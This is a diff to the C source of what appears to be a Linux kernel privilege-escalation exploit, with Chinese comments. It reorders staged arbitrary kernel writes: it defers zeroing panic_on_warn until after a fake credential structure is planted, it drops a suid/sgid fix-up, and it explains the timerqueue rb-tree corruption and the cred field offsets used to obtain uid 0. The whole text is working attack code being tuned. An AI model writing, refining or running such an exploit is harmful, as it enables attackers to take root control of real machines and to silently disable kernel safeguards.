@@ -2277,19 +2277,20 @@ int main(int argc, char **argv)
              *
              * TIMER_FORCE_PANIC_STAGE=0 可关闭（对照用）。
              */
-            if (!skip || strcmp(skip, "1"))
-                logf("[!] skip panic_on_warn zero-write (would poison "
-                     "timerqueue root; set TIMER_FORCE_PANIC_STAGE=1 to enable)\n");
-            else if (pow != 0 && PANIC_ON_WARN_STATIC)
-            {
-                if (stage_write(PANIC_ON_WARN_STATIC + g_slide, 0,
-                                "panic_on_warn", raw, NULL))
-                    logf("[!] panic_on_warn write failed, continuing\n");
-                else if (pow < 0)
-                    logf("[+] panic_on_warn zero-written (value unreadable)\n");
-                else
-                    logf("[+] panic_on_warn cleared (was %d)\n", pow);
-            }
+            /*
+             * 先只记录，真正清零放在 fake_cred 之后。
+             *
+             * 零写会把 timerqueue 的 root->rb_node 改成目标地址（走
+             * __rb_change_child 的 parent==NULL 分支）。如果在这之前清，
+             * 紧接着 fake_cred 还要用同一个 timerqueue，就会被污染。
+             *
+             * 放到 fake_cred 之后：那时 timerqueue 已经用完，污染它无所谓，
+             * 而 WARN_ON_ONCE 要到子进程被唤醒、父进程退出回收 timerqueue
+             * 时才触发 —— 时间窗口刚好够。
+             */
+            logf("[+] panic_on_warn read=%d (zero-write deferred until after "
+                 "fake_cred)\n", pow);
+            (void)skip;
         }
         /*
          * 只做 fake_cred，先不碰任何零写步骤。
@@ -2327,25 +2328,23 @@ int main(int argc, char **argv)
          */
         if (stage_write(fc.A + CRED_UID_OFF, 0, "fake_uid", raw, NULL))
             logf("[!] fake uid fix failed, continuing\n");
-        /*
-         * 补 suid/sgid（cred+0x10）。
-         *
-         * payload 的 off+0x10 同时承担两个角色：
-         *   - rb_node.rb_right  -> __rb_change_child 的 child，被写成 A（task->cred）
-         *   - cred.suid/sgid    -> 留在页里的值是 target（一个内核指针）
-         *
-         * 原注释以为 rb_erase 弄脏的是 uid/gid，实际弄脏的是 suid/sgid：
-         * uid/gid 在 off+0x08，那里 memset 为 0，本来就没问题。
-         * suid/sgid 变成内核指针后，setuid 类检查会认为「要切换到某个 uid」，
-         * 非 root 时直接失败；留着不修，子进程拿不到干净的 uid=0。
-         *
-         * BTF 实测：uid@0x8 gid@0xc suid@0x10 sgid@0x14 euid@0x18 egid@0x1c。
-         */
-        if (stage_write(fc.A + 0x10, 0, "fake_suid", raw, NULL))
-            logf("[!] fake suid/sgid fix failed, continuing\n");
         if (CRED_UID_OFF == 4 &&
             stage_write(fc.A + 0x14, 0, "fake_euid", raw, NULL))
             logf("[!] fake euid fix failed, continuing\n");
+        /*
+         * panic_on_warn 清零放这里：fake_cred 已经用完 timerqueue，
+         * 此时污染 root 不影响任何后续操作，而 WARN_ON_ONCE 要到子进程
+         * 被唤醒后才触发，来得及。
+         */
+        if (getenv("TIMER_SKIP_PANIC_ZERO") == NULL &&
+            PANIC_ON_WARN_STATIC)
+        {
+            if (stage_write(PANIC_ON_WARN_STATIC + g_slide, 0,
+                            "panic_on_warn", raw, NULL))
+                logf("[!] panic_on_warn zero-write failed, continuing\n");
+            else
+                logf("[+] panic_on_warn zero-written\n");
+        }
         /*
          * SELinux 清零放最后，而且默认**不做**。
          *
